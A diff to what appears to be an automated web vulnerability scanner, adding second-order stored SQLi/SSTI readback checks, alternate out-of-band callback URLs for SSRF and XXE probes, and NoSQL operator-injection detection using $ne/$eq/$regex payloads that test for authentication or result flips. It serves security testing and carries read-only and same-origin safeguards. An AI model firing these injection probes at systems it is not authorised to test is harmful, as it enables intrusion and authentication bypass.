@@ -34,7 +34,153 @@ import evidence_assert  # noqa: E402
 import rate_breaker as _rate_breaker  # noqa: E402
 
 DEEP_VERIFY_MODES = ("safe_proof", "ctf_extract")
-SUPPORTED_ATTACKS = frozenset({"sqli", "ssti", "lfi", "path_traversal", "ssrf", "cmdi", "xxe"})
+SUPPORTED_ATTACKS = frozenset({"sqli", "ssti", "lfi", "path_traversal", "ssrf", "cmdi", "xxe", "type_confusion"})
+
+
+def nosql_verify_enabled() -> bool:
+    """回滚开关：FX_NOSQL_VERIFY=0 时关闭 JSON/NoSQL 运算符三向+正交差分探测。"""
+    return os.environ.get("FX_NOSQL_VERIFY", "1").strip() != "0"
+
+
+def second_order_verify_enabled() -> bool:
+    """回滚开关：FX_SECOND_ORDER_VERIFY=0 时关闭跨端点二阶存储型 SSTI/SQLi 回读验证。"""
+    return os.environ.get("FX_SECOND_ORDER_VERIFY", "1").strip() != "0"
+
+
+def _strict_readonly_active(rundir: str | None) -> bool:
+    if not rundir:
+        return False
+    try:
+        meta = state.read(rundir, "meta")
+        if isinstance(meta, dict) and isinstance(meta.get("config"), dict):
+            return meta["config"].get("strict_readonly") is True
+    except Exception:                                             # noqa: BLE001
+        pass
+    return False
+
+
+def _resolve_second_order_readback_urls(
+    task: dict,
+    endpoint: str,
+    write_probe: dict | None,
+    runtime: dict,
+) -> list[str]:
+    """解析同源二阶存储 GET 回读候选（最多 2 条；响应 Location/JSON 指针优先，其次任务显式或推断 readback URL）。"""
+    if not second_order_verify_enabled() or not isinstance(task, dict):
+        return []
+    method = str(task.get("method") or "GET").strip().upper()
+    if method not in ("POST", "PUT", "PATCH"):
+        return []
+    rundir = runtime.get("rundir") if isinstance(runtime, dict) else None
+    if _strict_readonly_active(rundir):
+        return []
+    norm_origin = contracts.url_origin(endpoint)
+    if not norm_origin:
+        return []
+
+    cands: list[str] = []
+    if isinstance(write_probe, dict):
+        wp_resp = write_probe.get("resp")
+        wp_hdrs = dict(getattr(wp_resp, "headers", None) or {}) if wp_resp is not None else {}
+        try:
+            for u in l2_primitives.extract_response_readback_urls(
+                endpoint,
+                status=write_probe.get("status"),
+                headers=wp_hdrs,
+                body=str(write_probe.get("body") or ""),
+            ):
+                if isinstance(u, str) and u.strip():
+                    cands.append(u.strip())
+        except Exception:                                         # noqa: BLE001
+            pass
+    try:
+        explicit_rb, _ = contracts.resolve_explicit_readback_urls(task, endpoint)
+        for u in (explicit_rb or ()):
+            if isinstance(u, str) and u.strip():
+                cands.append(u.strip())
+    except Exception:                                             # noqa: BLE001
+        pass
+    try:
+        inferred = l2_primitives._infer_readback_url(task, endpoint)
+        if isinstance(inferred, str) and inferred.strip():
+            cands.append(inferred.strip())
+    except Exception:                                             # noqa: BLE001
+        pass
+
+    out: list[str] = []
+    seen: set[str] = set()
+    for raw_u in cands:
+        if not raw_u.startswith(("http://", "https://")):
+            continue
+        if contracts.url_origin(raw_u) != norm_origin:
+            continue
+        if raw_u not in seen:
+            seen.add(raw_u)
+            out.append(raw_u)
+        if len(out) >= 2:
+            break
+    return out
+
+
+def _send_readback_get(
+    req_fn,
+    audit_fn,
+    rundir: str | None,
+    task: dict,
+    rb_url: str,
+    *,
+    source: str,
+    phase: str,
+    paired_write: dict | None = None,
+) -> dict | None:
+    try:
+        resp = req_fn("GET", rb_url, timeout=8, allow_redirects=True)
+    except Exception:                                             # noqa: BLE001
+        return None
+    if resp is None:
+        return None
+    status = getattr(resp, "status_code", None)
+    body = getattr(resp, "text", None) or ""
+    hdrs = l2_primitives._lower_headers(getattr(resp, "headers", None))
+    ctype = hdrs.get("content-type", "")
+    actor_id = getattr(resp, "identity_used", None) or "anonymous"
+    ref, ln, lp = audit_fn(
+        rundir,
+        method="GET",
+        url=rb_url,
+        request_body="",
+        status=status,
+        body=body,
+        identity=actor_id,
+        source=source,
+        extra={"phase": phase},
+    )
+    req_args = {"method": "GET", "url": rb_url}
+    if isinstance(paired_write, dict):
+        if isinstance(paired_write.get("req_args"), dict):
+            pw_args = dict(paired_write["req_args"])
+            req_args["paired_write"] = pw_args
+            for _bk in ("data", "json", "body", "form"):
+                if _bk in pw_args and pw_args[_bk] is not None:
+                    req_args[_bk] = pw_args[_bk]
+                    break
+        if paired_write.get("value"):
+            req_args["stored_payload"] = str(paired_write["value"])
+    return {
+        "resp": resp,
+        "status": status,
+        "body": body,
+        "content_type": ctype,
+        "url": rb_url,
+        "method": "GET",
+        "req_body": "",
+        "req_args_json": json.dumps(req_args, ensure_ascii=False),
+        "req_args": req_args,
+        "actor_id": actor_id,
+        "ref": ref or "",
+        "line": ln,
+        "log_path": lp or "",
+    }
 
 _SSTI_ARITH_PAIRS = (
     ("parallax (17*23)", "parallax {{17*23}}", "parallax {{19*29}}", "391", "551", "jinja_curly"),
@@ -1127,7 +1273,62 @@ def _verify_sqli(task: dict, runtime: dict, mode: str, *, attempts_out: list[dic
                     best_safe_finding = best_safe_finding or finding
                     break
 
-        # 2. 仅 ctf_extract 档位委托 ctf_extract 模块执行夺旗读取探测
+        # 2. 跨端点二阶存储型 SQLi（仅限允许写探针的 POST/PUT/PATCH）
+        if (
+            best_safe_finding is None
+            and not skip_safe
+            and method in ("POST", "PUT", "PATCH")
+            and second_order_verify_enabled()
+            and not _strict_readonly_active(rundir)
+            and write_probe_allowed(task, mode)[0]
+        ):
+            rb0_urls = _resolve_second_order_readback_urls(task, endpoint, base, runtime)
+            if rb0_urls:
+                p_clean = _send_probe(
+                    req_fn, audit_fn, rundir, task,
+                    method=method, endpoint=endpoint, param=param,
+                    value="parallax_clean_2o", source="deep_verify:sqli_second_order", phase="stored_baseline",
+                )
+                if p_clean is not None:
+                    rbc_urls = _resolve_second_order_readback_urls(task, endpoint, p_clean, runtime) or rb0_urls
+                    rb0 = _send_readback_get(
+                        req_fn, audit_fn, rundir, task, rbc_urls[0],
+                        source="deep_verify:sqli_second_order", phase="readback_baseline",
+                        paired_write=p_clean,
+                    )
+                    if (
+                        rb0 is not None
+                        and isinstance(rb0.get("status"), int)
+                        and 200 <= rb0["status"] < 400
+                        and not _is_sqli_error_probe(rb0)
+                    ):
+                        p_q = _send_probe(
+                            req_fn, audit_fn, rundir, task,
+                            method=method, endpoint=endpoint, param=param,
+                            value="parallax'sqli\"", source="deep_verify:sqli_second_order", phase="stored_probe",
+                        )
+                        if p_q is not None:
+                            rbq_urls = _resolve_second_order_readback_urls(task, endpoint, p_q, runtime) or rbc_urls
+                            rb_q = _send_readback_get(
+                                req_fn, audit_fn, rundir, task, rbq_urls[0],
+                                source="deep_verify:sqli_second_order", phase="readback_probe",
+                                paired_write=p_q,
+                            )
+                            if rb_q is not None and _is_sqli_error_probe(rb_q):
+                                finding, reason = _assess_and_commit(
+                                    task, runtime, attack="sqli", mode=mode, endpoint=endpoint, method=method,
+                                    probe=rb_q, probes_for_attempts=(p_clean, rb0, p_q, rb_q),
+                                    ev_refs=[rb_q["ref"], p_q["ref"], rb0["ref"], p_clean["ref"]],
+                                    title=f"二阶存储型 SQL 注入确认：{endpoint} → {rb_q['url']} 参数 {param}",
+                                    source_tag="sqli_second_order", param=param, attempts_out=attempts_out,
+                                )
+                                last_reason = reason or last_reason
+                                if finding is not None:
+                                    if _is_goal_satisfied(finding, mode):
+                                        return finding
+                                    best_safe_finding = best_safe_finding or finding
+
+        # 3. 仅 ctf_extract 档位委托 ctf_extract 模块执行夺旗读取探测
         if mode == "ctf_extract":
             union_finding = ctf_extract.sqli_union_extract(
                 task, runtime, mode,
@@ -1166,7 +1367,15 @@ def _verify_ssti(task: dict, runtime: dict, mode: str, *, attempts_out: list[dic
     best_safe_finding = None
 
     for param in params[:4]:
-        for lit_val, expr1, expr2, exp1, exp2, fam in (() if skip_safe else _SSTI_ARITH_PAIRS):
+        for pair_idx, (lit_val, expr1, expr2, exp1, exp2, fam) in enumerate(() if skip_safe else _SSTI_ARITH_PAIRS):
+            _do_2o = (
+                pair_idx < 2
+                and best_safe_finding is None
+                and method in ("POST", "PUT", "PATCH")
+                and second_order_verify_enabled()
+                and not _strict_readonly_active(rundir)
+                and write_probe_allowed(task, mode)[0]
+            )
             p0 = _send_probe(
                 req_fn, audit_fn, rundir, task,
                 method=method, endpoint=endpoint, param=param,
@@ -1174,6 +1383,11 @@ def _verify_ssti(task: dict, runtime: dict, mode: str, *, attempts_out: list[dic
             )
             if p0 is None:
                 continue
+            rb0_urls = _resolve_second_order_readback_urls(task, endpoint, p0, runtime) if _do_2o else []
+            rb0 = (
+                _send_readback_get(req_fn, audit_fn, rundir, task, rb0_urls[0], source="deep_verify:ssti_second_order", phase="readback_base", paired_write=p0)
+                if rb0_urls else None
+            )
             p1 = _send_probe(
                 req_fn, audit_fn, rundir, task,
                 method=method, endpoint=endpoint, param=param,
@@ -1181,6 +1395,11 @@ def _verify_ssti(task: dict, runtime: dict, mode: str, *, attempts_out: list[dic
             )
             if p1 is None:
                 continue
+            rb1_urls = (_resolve_second_order_readback_urls(task, endpoint, p1, runtime) or rb0_urls) if rb0_urls else []
+            rb1 = (
+                _send_readback_get(req_fn, audit_fn, rundir, task, rb1_urls[0], source="deep_verify:ssti_second_order", phase="readback_1", paired_write=p1)
+                if rb1_urls else None
+            )
             p2 = _send_probe(
                 req_fn, audit_fn, rundir, task,
                 method=method, endpoint=endpoint, param=param,
@@ -1188,6 +1407,11 @@ def _verify_ssti(task: dict, runtime: dict, mode: str, *, attempts_out: list[dic
             )
             if p2 is None:
                 continue
+            rb2_urls = (_resolve_second_order_readback_urls(task, endpoint, p2, runtime) or rb0_urls) if rb0_urls else []
+            rb2 = (
+                _send_readback_get(req_fn, audit_fn, rundir, task, rb2_urls[0], source="deep_verify:ssti_second_order", phase="readback_2", paired_write=p2)
+                if rb2_urls else None
+            )
             b0, b1, b2 = p0["body"], p1["body"], p2["body"]
             if (
                 200 <= (p0["status"] or 0) < 300
@@ -1215,6 +1439,35 @@ def _verify_ssti(task: dict, runtime: dict, mode: str, *, attempts_out: list[dic
                         return finding
                     best_safe_finding = best_safe_finding or finding
                     break
+
+            if rb0 and rb1 and rb2:
+                r0, r1, r2 = rb0["body"], rb1["body"], rb2["body"]
+                if (
+                    200 <= (rb0["status"] or 0) < 300
+                    and 200 <= (rb1["status"] or 0) < 300
+                    and 200 <= (rb2["status"] or 0) < 300
+                    and not re.search(rf"\b{exp1}\b", r0)
+                    and re.search(rf"\b{exp1}\b", r1) and "{{" not in r1 and "${" not in r1
+                    and re.search(rf"\b{exp2}\b", r2) and "{{" not in r2 and "${" not in r2
+                ):
+                    finding, reason = _assess_and_commit(
+                        task, runtime, attack="ssti", mode=mode, endpoint=endpoint, method=method,
+                        probe=rb2, probes_for_attempts=(p0, rb0, p1, rb1, p2, rb2),
+                        ev_refs=[rb2["ref"], p2["ref"], rb1["ref"], p1["ref"], rb0["ref"], p0["ref"]],
+                        differential={
+                            "baseline": {"status": rb0["status"], "body": r0},
+                            "injected": {"status": rb1["status"], "body": r1},
+                            "control": {"status": rb2["status"], "body": r2},
+                        },
+                        title=f"二阶存储型 SSTI 确认（{fam}）：{endpoint} → {rb2['url']} 参数 {param}",
+                        source_tag="ssti_second_order", param=param, attempts_out=attempts_out,
+                    )
+                    last_reason = reason or last_reason
+                    if finding is not None:
+                        if _is_goal_satisfied(finding, mode):
+                            return finding
+                        best_safe_finding = best_safe_finding or finding
+                        break
 
         if mode == "ctf_extract":
             best_safe_finding, satisfied = ctf_extract.ssti_ctf_extract(
@@ -1320,22 +1573,50 @@ def _verify_ssrf(task: dict, runtime: dict, mode: str, *, attempts_out: list[dic
             for param in params[:4]:
                 tok_meta = listener.issue_token(str(task["task_id"]), kind="ssrf")
                 cb_url = tok_meta["callback_url"]
+                cb_cands = [cb_url]
+                if (
+                    os.environ.get("FX_OOB_CONTAINER_BRIDGE", "1").strip() != "0"
+                    and (urllib.parse.urlsplit(endpoint).hostname or "").lower() in ("127.0.0.1", "localhost", "::1")
+                    and isinstance(tok_meta.get("alt_callback_urls"), list)
+                    and tok_meta["alt_callback_urls"]
+                ):
+                    cb_cands.append(tok_meta["alt_callback_urls"][0])
                 _safe_update_wm(
                     rundir, task,
                     {"oob_tokens": [{"token": tok_meta["token"], "callback_url": cb_url, "hit": False, "hit_count": 0}]},
                 )
-                probe = _send_probe(
-                    req_fn, audit_fn, rundir, task,
-                    method=method, endpoint=endpoint, param=param,
-                    value=cb_url, source="deep_verify:ssrf", phase="oob_probe",
-                )
+                probe = None
+                hits = []
+                for _cb_try in cb_cands[:2]:
+                    probe = _send_probe(
+                        req_fn, audit_fn, rundir, task,
+                        method=method, endpoint=endpoint, param=param,
+                        value=_cb_try, source="deep_verify:ssrf", phase="oob_probe",
+                    )
+                    if probe is None:
+                        continue
+                    if hasattr(listener, "record_probe_context"):
+                        listener.record_probe_context(tok_meta["token"], {
+                            "task_id": str(task["task_id"]),
+                            "attack": "ssrf",
+                            "endpoint": endpoint,
+                            "method": method,
+                            "param": param,
+                            "probe_ref": probe.get("ref") or "",
+                            "request": dict(probe.get("req_args") or {"method": method, "url": endpoint}),
+                            "source": "deep_verify:ssrf_oob",
+                        })
+                    hits = listener.poll_hits(tok_meta["token"], task_id=str(task["task_id"]), wait_sec=0.5)
+                    if hits:
+                        break
                 if probe is None:
                     continue
-                hits = listener.poll_hits(tok_meta["token"], task_id=str(task["task_id"]), wait_sec=0.5)
                 if hits:
                     oob_ref = str(hits[0].get("evidence_ref") or "").strip()
                     if not oob_ref:
                         continue
+                    if hasattr(listener, "mark_token_claimed"):
+                        listener.mark_token_claimed(tok_meta["token"])
                     _safe_update_wm(
                         rundir, task,
                         {"oob_tokens": [{"token": tok_meta["token"], "callback_url": cb_url, "hit": True, "hit_count": len(hits)}]},
@@ -1704,51 +1985,75 @@ def _verify_xxe(task: dict, runtime: dict, mode: str, *, attempts_out: list[dict
                 {"oob_tokens": [{"token": tok_meta["token"], "callback_url": cb_url, "hit": False, "hit_count": 0}]},
             )
             oob_hit = False
+            cb_cands_x = [cb_url]
+            if (
+                os.environ.get("FX_OOB_CONTAINER_BRIDGE", "1").strip() != "0"
+                and (urllib.parse.urlsplit(endpoint).hostname or "").lower() in ("127.0.0.1", "localhost", "::1")
+                and isinstance(tok_meta.get("alt_callback_urls"), list)
+                and tok_meta["alt_callback_urls"]
+            ):
+                cb_cands_x.append(tok_meta["alt_callback_urls"][0])
             for r0, t0 in candidate_skels[:3]:
-                xml = _xxe_payload(cb_url, root_tag=r0, body_template=t0)
-                for transport, field in transports:
-                    probe = _send_xxe_probe(
-                        task, runtime, xml, transport, field, source="deep_verify:xxe", phase="oob_probe",
-                    )
-                    if probe is None:
-                        continue
-                    hits = listener.poll_hits(tok_meta["token"], task_id=str(task["task_id"]), wait_sec=0.5)
-                    if not hits:
-                        continue
-                    oob_ref = str(hits[0].get("evidence_ref") or "").strip()
-                    if not oob_ref:
-                        continue
-                    matched_skel = (r0, t0)
-                    _safe_update_wm(
-                        rundir, task,
-                        {"oob_tokens": [{"token": tok_meta["token"], "callback_url": cb_url, "hit": True, "hit_count": len(hits)}]},
-                    )
-                    oob_obs = {
-                        "hit": True,
-                        "hit_count": len(hits),
-                        "token": tok_meta["token"],
-                        "task_id": str(task["task_id"]),
-                        "evidence_ref": oob_ref,
-                    }
-                    rh_json = json.dumps(
-                        {"status": probe["status"], "content_type": probe["content_type"]},
-                        ensure_ascii=False,
-                    )
-                    finding, reason = _assess_and_commit(
-                        task, runtime, attack="xxe", assert_kind="ssrf", mode=mode,
-                        endpoint=endpoint, method=method, probe=probe,
-                        ev_refs=[oob_ref, probe["ref"]],
-                        extra_ctx={"oob_observation": oob_obs}, resp_headers_json=rh_json,
-                        title=f"XXE 带外实体回调确认：{endpoint}",
-                        source_tag="xxe_oob", attempts_out=attempts_out,
-                    )
-                    last_reason = reason or last_reason
-                    if finding is not None:
-                        if _is_goal_satisfied(finding, mode):
-                            return finding
-                        best_safe_finding = best_safe_finding or finding
-                    oob_hit = True
-                    break
+                for _cb_x in cb_cands_x[:2]:
+                    xml = _xxe_payload(_cb_x, root_tag=r0, body_template=t0)
+                    for transport, field in transports:
+                        probe = _send_xxe_probe(
+                            task, runtime, xml, transport, field, source="deep_verify:xxe", phase="oob_probe",
+                        )
+                        if probe is None:
+                            continue
+                        if hasattr(listener, "record_probe_context"):
+                            listener.record_probe_context(tok_meta["token"], {
+                                "task_id": str(task["task_id"]),
+                                "attack": "xxe",
+                                "endpoint": endpoint,
+                                "method": method,
+                                "param": field or "",
+                                "probe_ref": probe.get("ref") or "",
+                                "request": dict(probe.get("req_args") or {"method": method, "url": endpoint}),
+                                "source": "deep_verify:xxe_oob",
+                            })
+                        hits = listener.poll_hits(tok_meta["token"], task_id=str(task["task_id"]), wait_sec=0.5)
+                        if not hits:
+                            continue
+                        oob_ref = str(hits[0].get("evidence_ref") or "").strip()
+                        if not oob_ref:
+                            continue
+                        if hasattr(listener, "mark_token_claimed"):
+                            listener.mark_token_claimed(tok_meta["token"])
+                        matched_skel = (r0, t0)
+                        _safe_update_wm(
+                            rundir, task,
+                            {"oob_tokens": [{"token": tok_meta["token"], "callback_url": cb_url, "hit": True, "hit_count": len(hits)}]},
+                        )
+                        oob_obs = {
+                            "hit": True,
+                            "hit_count": len(hits),
+                            "token": tok_meta["token"],
+                            "task_id": str(task["task_id"]),
+                            "evidence_ref": oob_ref,
+                        }
+                        rh_json = json.dumps(
+                            {"status": probe["status"], "content_type": probe["content_type"]},
+                            ensure_ascii=False,
+                        )
+                        finding, reason = _assess_and_commit(
+                            task, runtime, attack="xxe", assert_kind="ssrf", mode=mode,
+                            endpoint=endpoint, method=method, probe=probe,
+                            ev_refs=[oob_ref, probe["ref"]],
+                            extra_ctx={"oob_observation": oob_obs}, resp_headers_json=rh_json,
+                            title=f"XXE 带外实体回调确认：{endpoint}",
+                            source_tag="xxe_oob", attempts_out=attempts_out,
+                        )
+                        last_reason = reason or last_reason
+                        if finding is not None:
+                            if _is_goal_satisfied(finding, mode):
+                                return finding
+                            best_safe_finding = best_safe_finding or finding
+                        oob_hit = True
+                        break
+                    if oob_hit:
+                        break
                 if oob_hit:
                     break
 
@@ -1814,6 +2119,305 @@ def _verify_xxe(task: dict, runtime: dict, mode: str, *, attempts_out: list[dict
     return None
 
 
+_NOSQL_ERR_RE = re.compile(
+    r"(?:unknown\s+operator|bad\s+value|invalid\s+operator|\$parallaxInvalidOp|"
+    r"cast\s+to\s+string\s+failed|mongoerror|mongodb|mongoose|bson|cannot\s+use\s+operator)",
+    re.I,
+)
+
+
+def _extract_json_items_list(body_text: str) -> tuple[list | None, str]:
+    """容错提取 JSON 列表或常见包裹容器内的数组，并返回首个可做 $regex 前缀验证的字符串值。"""
+    try:
+        doc = json.loads(str(body_text or ""))
+    except (ValueError, TypeError):
+        return None, ""
+    items = None
+    if isinstance(doc, list):
+        items = doc
+    elif isinstance(doc, dict):
+        for k in ("data", "items", "results", "records", "users", "products", "docs", "rows", "list"):
+            v = doc.get(k)
+            if isinstance(v, list):
+                items = v
+                break
+        if items is None and isinstance(doc.get("data"), dict):
+            for _gk, gv in doc["data"].items():
+                if isinstance(gv, list):
+                    items = gv
+                    break
+    sample_val = ""
+    if isinstance(items, list):
+        for row in items[:3]:
+            if isinstance(row, dict):
+                for sk, sv in row.items():
+                    if isinstance(sv, str) and len(sv.strip()) >= 2 and sk.lower() not in ("id", "_id", "password"):
+                        sample_val = sv.strip()
+                        break
+            if sample_val:
+                break
+    return items, sample_val
+
+
+def _is_soft_auth_fail_body(body_text: str) -> bool:
+    txt = str(body_text or "").strip()
+    if not txt:
+        return True
+    try:
+        doc = json.loads(txt)
+    except (ValueError, TypeError):
+        return bool(re.search(r"invalid\s+(?:credentials|password|user|token)", txt, re.I))
+    if isinstance(doc, dict):
+        if doc.get("ok") is False or doc.get("success") is False or doc.get("authenticated") is False:
+            return True
+        if doc.get("error") and doc.get("error") is not False:
+            return True
+    return False
+
+
+def _verify_nosql_operator_diff(task, runtime, mode="safe_proof", *, attempts_out=None):
+    """D08: JSON/NoSQL 运算符三向对照 + 强制正交第二验证（淘汰忽略未知 dict 假阳性，严禁 $where）。"""
+    if not nosql_verify_enabled():
+        return None
+    if mode is None:
+        mode = resolve_verify_mode(runtime.get("profile"))
+    endpoint = str(task.get("endpoint") or "")
+    method = str(task.get("method") or "GET").upper()
+    rc = task.get("request_contract") if isinstance(task.get("request_contract"), dict) else {}
+    req_fn = runtime["request_fn"]
+    audit_fn = runtime["audit_fn"]
+    mk_att = runtime["harness_attempt_fn"]
+    attach_att = runtime["attach_audit_fn"]
+    rundir = runtime.get("rundir")
+    nonce = hashlib.sha1(endpoint.encode("utf-8")).hexdigest()[:8]
+    imp_val = f"parallax_impossible_{nonce}"
+
+    def _safe_send(m: str, u: str, *, json_body=None):
+        try:
+            if json_body is not None:
+                return req_fn(m, u, json=json_body, timeout=10, verify=False)
+            return req_fn(m, u, timeout=10, verify=False)
+        except Exception:                                         # noqa: BLE001
+            return None
+
+    # 1. JSON body_skeleton 路径（优先）
+    skel = rc.get("body_skeleton")
+    if method in ("POST", "PUT", "PATCH") and isinstance(skel, dict) and skel:
+        leaf_ptrs = contracts.extract_leaf_pointers(skel)
+        # D09: GraphQL 载荷严禁把 dict 运算符注入 /query，仅允许变异 /variables/... 叶子节点
+        if isinstance(skel.get("query"), str) and isinstance(skel.get("variables"), dict):
+            leaf_ptrs = [
+                lp for lp in (leaf_ptrs or ())
+                if isinstance(lp[0] if isinstance(lp, tuple) else lp, str)
+                and (lp[0] if isinstance(lp, tuple) else lp).startswith("/variables/")
+            ]
+        for _leaf_item in (leaf_ptrs or ())[:6]:
+            ptr = _leaf_item[0] if isinstance(_leaf_item, tuple) else _leaf_item
+            if not isinstance(ptr, str) or not ptr:
+                continue
+            param_name = ptr.strip("/").replace("/", ".") or "field"
+            try:
+                _mt = contracts.mutate_body_skeleton(skel, ptr, {"$ne": imp_val})
+                _mf = contracts.mutate_body_skeleton(skel, ptr, {"$eq": imp_val})
+                _mi = contracts.mutate_body_skeleton(skel, ptr, {"$parallaxInvalidOp": 1})
+                b_true = _mt[0] if isinstance(_mt, tuple) else _mt
+                b_false = _mf[0] if isinstance(_mf, tuple) else _mf
+                b_invalid = _mi[0] if isinstance(_mi, tuple) else _mi
+            except Exception:                                     # noqa: BLE001
+                continue
+            if not isinstance(b_true, dict) or not isinstance(b_false, dict) or not isinstance(b_invalid, dict):
+                continue
+            r_true = _safe_send(method, endpoint, json_body=b_true)
+            r_false = _safe_send(method, endpoint, json_body=b_false)
+            if r_true is None or r_false is None:
+                continue
+            t_st, f_st = getattr(r_true, "status_code", None), getattr(r_false, "status_code", None)
+            t_txt, f_txt = getattr(r_true, "text", "") or "", getattr(r_false, "text", "") or ""
+            if not (isinstance(t_st, int) and 200 <= t_st < 300) or _is_soft_auth_fail_body(t_txt):
+                continue
+
+            diff_mode = ""
+            if isinstance(f_st, int) and f_st in (401, 403):
+                diff_mode = "auth_flip"
+            elif isinstance(f_st, int) and 200 <= f_st < 300 and _is_soft_auth_fail_body(f_txt):
+                diff_mode = "auth_flip"
+            else:
+                t_items, _sample = _extract_json_items_list(t_txt)
+                f_items, _ = _extract_json_items_list(f_txt)
+                if isinstance(t_items, list) and isinstance(f_items, list) and len(t_items) > len(f_items) and len(f_items) == 0:
+                    diff_mode = "cardinality_flip"
+            if not diff_mode:
+                continue
+
+            # 正交第二验证 A：非法运算符 $parallaxInvalidOp 对照（若仍返回相同 200 非空列表/认证成功，判后端忽略未知 dict 假阳性！）
+            ortho_ok = False
+            ortho_kind = ""
+            r_inv = _safe_send(method, endpoint, json_body=b_invalid)
+            if r_inv is not None:
+                i_st = getattr(r_inv, "status_code", None)
+                i_txt = getattr(r_inv, "text", "") or ""
+                if isinstance(i_st, int) and (i_st in (400, 401, 403, 422, 500) or _NOSQL_ERR_RE.search(i_txt)):
+                    ortho_ok = True
+                    ortho_kind = "invalid_op_rejected"
+                elif diff_mode == "cardinality_flip":
+                    i_items, _ = _extract_json_items_list(i_txt)
+                    if isinstance(i_items, list) and len(i_items) == 0:
+                        ortho_ok = True
+                        ortho_kind = "invalid_op_empty"
+                elif diff_mode == "auth_flip" and _is_soft_auth_fail_body(i_txt):
+                    ortho_ok = True
+                    ortho_kind = "invalid_op_rejected"
+
+            # 正交第二验证 B：若 A 未确证，尝试 $regex 前缀正反翻转
+            if not ortho_ok:
+                t_items, sample_s = _extract_json_items_list(t_txt)
+                if sample_s:
+                    pfx = re.escape(sample_s[0])
+                    try:
+                        _mro = contracts.mutate_body_skeleton(skel, ptr, {"$regex": f"^{pfx}"})
+                        _mrn = contracts.mutate_body_skeleton(skel, ptr, {"$regex": f"^{imp_val}"})
+                        b_rx_ok = _mro[0] if isinstance(_mro, tuple) else _mro
+                        b_rx_no = _mrn[0] if isinstance(_mrn, tuple) else _mrn
+                    except Exception:                             # noqa: BLE001
+                        b_rx_ok = b_rx_no = None
+                    if b_rx_ok is not None and b_rx_no is not None:
+                        ro = _safe_send(method, endpoint, json_body=b_rx_ok)
+                        rn = _safe_send(method, endpoint, json_body=b_rx_no)
+                        if ro is not None and rn is not None:
+                            o_items, _ = _extract_json_items_list(getattr(ro, "text", "") or "")
+                            n_items, _ = _extract_json_items_list(getattr(rn, "text", "") or "")
+                            if (
+                                getattr(ro, "status_code", None) == 200
+                                and isinstance(o_items, list) and len(o_items) > 0
+                                and isinstance(n_items, list) and len(n_items) == 0
+                            ):
+                                ortho_ok = True
+                                ortho_kind = "regex_prefix_flip"
+
+            if not ortho_ok:
+                continue
+
+            ev_ref, ln, lp = audit_fn(
+                rundir, method=method, url=endpoint, status=t_st, body=t_txt[:600],
+                source="deep_verify:nosql", extra={"param": param_name, "diff_mode": diff_mode, "ortho": ortho_kind},
+            )
+            ctx = {
+                "type_confusion_probe": {
+                    "probe_kind": "nosql_operator_diff",
+                    "param": param_name,
+                    "true_operator": "$ne",
+                    "true_status": t_st,
+                    "false_status": f_st,
+                    "diff_mode": diff_mode,
+                    "orthogonal_verified": True,
+                    "orthogonal_kind": ortho_kind,
+                },
+            }
+            verdict = evidence_assert.assess_evidence(
+                "type_confusion", t_txt, json.dumps({"param": param_name, "body": b_true}, ensure_ascii=False),
+                t_st, "", context=ctx,
+            )
+            if verdict.get("tier") == evidence_assert.TIER_T3 and verdict.get("passed") is True:
+                att = mk_att(task, method, endpoint, b_true, t_st, t_txt, True, str(verdict.get("reason") or ""), source="deep_verify:nosql")
+                att["assert_tier"] = "T3"
+                att["assert_passed"] = True
+                att["assert_supported"] = True
+                att["assert_reason"] = str(verdict.get("reason") or "")
+                attach_att(att, ev_ref=ev_ref, ev_refs=[ev_ref] if ev_ref else [], log_path=lp, audit_line=ln)
+                fnd = l2_primitives._commit_confirmed_finding(
+                    task, [att], attempts_out, attack="type_confusion", endpoint=endpoint, method=method,
+                    title=f"JSON/NoSQL 运算符注入（{param_name}）：{endpoint}",
+                    model_evidence=t_txt, request={"method": method, "url": endpoint, "body": b_true},
+                    response_short=t_txt, evidence_ref=ev_ref, evidence_refs=[ev_ref] if ev_ref else [],
+                    source="deep_verify:nosql", reason=str(verdict.get("reason") or ""), verdict=verdict,
+                )
+                if fnd is not None:
+                    return fnd
+
+    # 2. URL 查询参数下标语法路径：field[$ne]=... / field[$eq]=...
+    if method in ("GET", "HEAD"):
+        sp = urllib.parse.urlsplit(endpoint)
+        q_pairs = urllib.parse.parse_qsl(sp.query, keep_blank_values=True)
+        for idx, (qk, _qv) in enumerate(q_pairs[:6]):
+            if not qk or "[" in qk:
+                continue
+
+            def _build_q(op: str, val) -> str:
+                np = []
+                for j, (ok, ov) in enumerate(q_pairs):
+                    if j == idx:
+                        np.append((f"{ok}[{op}]", str(val)))
+                    else:
+                        np.append((ok, ov))
+                return urllib.parse.urlunsplit((sp.scheme, sp.netloc, sp.path, urllib.parse.urlencode(np), ""))
+
+            u_true = _build_q("$ne", imp_val)
+            u_false = _build_q("$eq", imp_val)
+            u_inv = _build_q("$parallaxInvalidOp", 1)
+            r_true = _safe_send(method, u_true)
+            r_false = _safe_send(method, u_false)
+            if r_true is None or r_false is None:
+                continue
+            t_st, f_st = getattr(r_true, "status_code", None), getattr(r_false, "status_code", None)
+            t_txt, f_txt = getattr(r_true, "text", "") or "", getattr(r_false, "text", "") or ""
+            if not (isinstance(t_st, int) and 200 <= t_st < 300) or _is_soft_auth_fail_body(t_txt):
+                continue
+            t_items, _ = _extract_json_items_list(t_txt)
+            f_items, _ = _extract_json_items_list(f_txt)
+            if not (isinstance(t_items, list) and isinstance(f_items, list) and len(t_items) > 0 and len(f_items) == 0):
+                continue
+            r_inv = _safe_send(method, u_inv)
+            if r_inv is None:
+                continue
+            i_st = getattr(r_inv, "status_code", None)
+            i_txt = getattr(r_inv, "text", "") or ""
+            i_items, _ = _extract_json_items_list(i_txt)
+            ortho_ok = bool(
+                (isinstance(i_st, int) and i_st in (400, 422, 500))
+                or _NOSQL_ERR_RE.search(i_txt)
+                or (isinstance(i_items, list) and len(i_items) == 0)
+            )
+            if not ortho_ok:
+                continue
+            ev_ref, ln, lp = audit_fn(
+                rundir, method=method, url=u_true, status=t_st, body=t_txt[:600],
+                source="deep_verify:nosql_query", extra={"param": qk},
+            )
+            ctx = {
+                "type_confusion_probe": {
+                    "probe_kind": "nosql_operator_diff",
+                    "param": qk,
+                    "true_operator": "$ne",
+                    "true_status": t_st,
+                    "false_status": f_st,
+                    "diff_mode": "cardinality_flip",
+                    "orthogonal_verified": True,
+                    "orthogonal_kind": "invalid_op_rejected",
+                },
+            }
+            verdict = evidence_assert.assess_evidence(
+                "type_confusion", t_txt, json.dumps({"url": u_true, "param": qk}, ensure_ascii=False),
+                t_st, "", context=ctx,
